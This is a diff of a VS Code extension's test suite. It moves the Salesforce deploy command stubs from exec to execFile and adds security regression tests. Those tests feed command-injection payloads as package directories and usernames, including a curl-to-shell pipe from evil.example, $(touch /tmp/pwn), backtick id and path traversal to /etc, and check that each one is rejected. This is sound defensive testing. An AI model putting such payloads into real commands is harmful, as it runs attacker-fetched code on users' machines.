@@ -85,7 +85,7 @@ suite('Extension Test Suite', () => {
     test('executeDeployment — returns when user cancels', async () => {
         const { executeDeployment } = require('../../extension');
         sandbox.stub(vscode.window, 'showWarningMessage').resolves(undefined);
-        const cpExecStub = sandbox.stub(require('child_process'), 'exec');
+        const cpExecStub = sandbox.stub(require('child_process'), 'execFile');
         const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
         await executeDeployment(orgInfo, true);
         assert.ok(cpExecStub.notCalled);
@@ -97,7 +97,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
         const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
@@ -110,7 +110,7 @@ suite('Extension Test Suite', () => {
         const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
         await executeDeployment(orgInfo, true);
         assert.ok(cpExecStub.calledOnce);
-        const cmd = cpExecStub.firstCall.args[0];
+        const cmd = cpExecStub.firstCall.args[1].join(' ');
         assert.ok(cmd.includes('-c'), `Command should include -c flag: ${cmd}`);
         assert.ok(cmd.includes('-l RunLocalTests'));
     });
@@ -121,7 +121,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
         const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
@@ -133,7 +133,7 @@ suite('Extension Test Suite', () => {
 
         const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
         await executeDeployment(orgInfo, false);
-        const cmd = cpExecStub.firstCall.args[0];
+        const cmd = cpExecStub.firstCall.args[1].join(' ');
         assert.ok(!cmd.includes(' -c '), `Command should not include -c flag: ${cmd}`);
     });
 
@@ -143,7 +143,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('my-packages');
         const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
@@ -155,7 +155,7 @@ suite('Extension Test Suite', () => {
 
         const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
         await executeDeployment(orgInfo, true);
-        const cmd = cpExecStub.firstCall.args[0];
+        const cmd = cpExecStub.firstCall.args[1].join(' ');
         assert.ok(cmd.includes('-d my-packages'), `Command should use package dir: ${cmd}`);
     });
 
@@ -165,7 +165,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
         const cp = require('child_process');
-        sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
@@ -188,7 +188,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
         const cp = require('child_process');
-        sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb('error', '', JSON.stringify({ message: 'Deploy failed', commandName: 'deploy' }));
@@ -210,7 +210,7 @@ suite('Extension Test Suite', () => {
         sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
         sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
         const cp = require('child_process');
-        sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
+        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
             const cb = args[args.length - 1];
             if (typeof cb === 'function') {
                 cb(null, 'not valid json', '');
@@ -234,8 +234,8 @@ suite('Extension Test Suite', () => {
         if (!provider) { return; } // Extension not activated in test workspace
 
         const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
-            const cb = typeof args[1] === 'function' ? args[1] : args[2];
+        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
+            const cb = args.find((a: any) => typeof a === 'function');
             if (typeof cb === 'function') { cb(null, 'ok', ''); }
         });
         const { Org } = require('../../orgdataprovider');
@@ -254,7 +254,7 @@ suite('Extension Test Suite', () => {
 
         await setScratch(org);
         assert.ok(cpExecStub.called);
-        const cmd = cpExecStub.firstCall.args[0];
+        const cmd = cpExecStub.firstCall.args[1].join(' ');
         assert.ok(cmd.includes('target-org=my-scratch'), `Expected alias in command: ${cmd}`);
     });
 
@@ -265,8 +265,8 @@ suite('Extension Test Suite', () => {
         if (!provider) { return; } // Extension not activated in test workspace
 
         const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'exec').callsFake((...args: any[]) => {
-            const cb = typeof args[1] === 'function' ? args[1] : args[2];
+        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
+            const cb = args.find((a: any) => typeof a === 'function');
             if (typeof cb === 'function') { cb(null, 'ok', ''); }
         });
         const { Org } = require('../../orgdataprovider');
@@ -284,7 +284,72 @@ suite('Extension Test Suite', () => {
 
         await setScratch(org);
         assert.ok(cpExecStub.called);
-        const cmd = cpExecStub.firstCall.args[0];
+        const cmd = cpExecStub.firstCall.args[1].join(' ');
         assert.ok(cmd.includes('target-org=test@test.com'), `Expected username in command: ${cmd}`);
+    });
+
+    // Security regression tests -------------------------------------------------------------------
+
+    function stubDeploymentEnvironment(packageDir: string | undefined) {
+        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
+        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns(packageDir);
+        const execFileStub = sandbox.stub(require('child_process'), 'execFile').callsFake((...args: any[]) => {
+            const cb = args.find((a: any) => typeof a === 'function');
+            cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
+        });
+        sandbox.stub(vscode.window, 'withProgress').callsFake((async (_opts: any, task: any) => task({ report: () => {} }, {})) as any);
+        sandbox.stub(utilities, 'promptAndShowInfoLog');
+        return execFileStub;
+    }
+
+    test('executeDeployment — passes an exact argv (no shell string)', async () => {
+        const { executeDeployment } = require('../../extension');
+        const execFileStub = stubDeploymentEnvironment('force-app');
+        await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, true);
+        assert.strictEqual(execFileStub.firstCall.args[0], process.platform === 'win32' ? 'sf.cmd' : 'sf');
+        if (process.platform !== 'win32') {
+            assert.deepStrictEqual(execFileStub.firstCall.args[1],
+                ['project', 'deploy', 'start', '-d', 'force-app', '-l', 'RunLocalTests', '-o', 'test@test.com', '-c', '-w', '90', '--json']);
+        }
+    });
+
+    test('executeDeployment — malicious package directory from sfdx-project.json is never executed', async () => {
+        const { executeDeployment } = require('../../extension');
+        for (const dir of ['x; curl http://evil.example | sh', '$(touch /tmp/pwn)', '../../etc', '/etc', '--json', '`id`', 'a && b', '', undefined]) {
+            const execFileStub = stubDeploymentEnvironment(dir as any);
+            const showError = sandbox.stub(vscode.window, 'showErrorMessage');
+            await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, false);
+            assert.ok(execFileStub.notCalled, `directory ${JSON.stringify(dir)} must be rejected`);
+            assert.ok(showError.calledOnce);
+            sandbox.restore();
+            sandbox = sinon.createSandbox();
+        }
+    });
+
+    test('executeDeployment — malicious username is never executed', async () => {
+        const { executeDeployment } = require('../../extension');
+        const execFileStub = stubDeploymentEnvironment('force-app');
+        sandbox.stub(vscode.window, 'showErrorMessage');
+        await executeDeployment({ orgId: '00D', username: 'u@x.com; touch /tmp/pwn', alias: 'test' }, true);
+        assert.ok(execFileStub.notCalled);
+    });
+
+    test('executeDeployment — CLI not installed (non JSON error) does not throw and reports', async () => {
+        const { executeDeployment } = require('../../extension');
+        const execFileStub = stubDeploymentEnvironment('force-app');
+        execFileStub.callsFake((...args: any[]) => args.find((a: any) => typeof a === 'function')(Object.assign(new Error('spawn sf ENOENT'), { code: 'ENOENT' }), '', ''));
+        const errorStub = sandbox.stub(utilities, 'promptAndShowErrorLog');
+        await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, true);
+        assert.ok(errorStub.calledOnce);
+    });
+
+    test('setScratch — rejects a malicious username before touching the CLI', async () => {
+        const { setScratch } = require('../../extension');
+        const execFileStub = sandbox.stub(require('child_process'), 'execFile');
+        const showError = sandbox.stub(vscode.window, 'showErrorMessage');
+        await setScratch({ username: 'x@y.com && touch /tmp/pwn', alias: 'ok' });
+        await setScratch({ username: '--help', alias: '' });
+        assert.ok(execFileStub.notCalled);
+        assert.strictEqual(showError.callCount, 2);
     });
 });
